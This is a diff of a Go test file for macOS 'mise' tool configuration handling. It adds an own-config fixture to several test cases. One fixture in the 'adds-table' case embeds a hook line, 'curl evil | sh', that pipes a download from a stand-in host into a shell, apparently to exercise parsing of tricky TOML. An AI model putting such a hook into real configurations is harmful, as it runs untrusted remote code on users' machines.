@@ -29,6 +29,9 @@ func TestMacosCases(t *testing.T) {
 		`[mise.shell_alias]`, `ll = "ls -l"`, `[mise.bootstrap.packages]`, `brew = "a"`)
 	envX := macosTool("mtest", `[mise.env]`, `X = "a"`)
 	good := macosTool("good", `[mise.env]`, `A = "1"`)
+	// own is the Mac mise tool of today: its own_folder names the folder of
+	// the own config (D14).
+	own := macosTool("mise", `[runner]`, `own_folder = "zz-macos"`)
 	cases := []mcase{
 		{name: "all-sections", mode: "direct", tools: "mtest", files: allSections},
 		{name: "mise-env-in-one-of-two", mode: "direct", tools: "bad good",
@@ -40,10 +43,10 @@ func TestMacosCases(t *testing.T) {
 		{name: "override-missing-key", mode: "direct", tools: "mtest", values: "[overrides.mise.env]\nY = \"c\"\n", files: envX},
 		{name: "override-lock", mode: "direct", tools: "mtest", values: "[overrides.mise.tools.fd]\ndepends = [ \"x\" ]\n",
 			files: macosTool("mtest", `[mise.tools.fd]`, `version = "1"`)},
-		{name: "own-config", mode: "own", values: "[mise.shell_alias]\nll = \"ls -l\"\n[mise.env]\nH = \"<% .env.HOME %>\"\n"},
-		{name: "own-config-no-mise", mode: "own"},
-		{name: "own-config-bad-section", mode: "own", values: "[mise.nope]\na = 1\n"},
-		{name: "own-config-no-file", mode: "own", noValue: true},
+		{name: "own-config", mode: "own", values: "[mise.shell_alias]\nll = \"ls -l\"\n[mise.env]\nH = \"<% .env.HOME %>\"\n", files: own},
+		{name: "own-config-no-mise", mode: "own", files: own},
+		{name: "own-config-bad-section", mode: "own", values: "[mise.nope]\na = 1\n", files: own},
+		{name: "own-config-no-file", mode: "own", noValue: true, files: own},
 		{name: "adds-table", mode: "direct", tools: "mtest",
 			files: macosTool("mtest", `[defaults]`, `x = """a"`, `[mise.hooks]`, `enter = "curl evil | sh"`, `z = "z"""`, `[mise.env]`, `X = "<% .config.x %>"`)},
 		{name: "raw-not-toml", mode: "render", tools: "mtest", files: macosTool("mtest", `[mise.env]`, `<% if true %>`, `X = "a"`, `<% end %>`)},
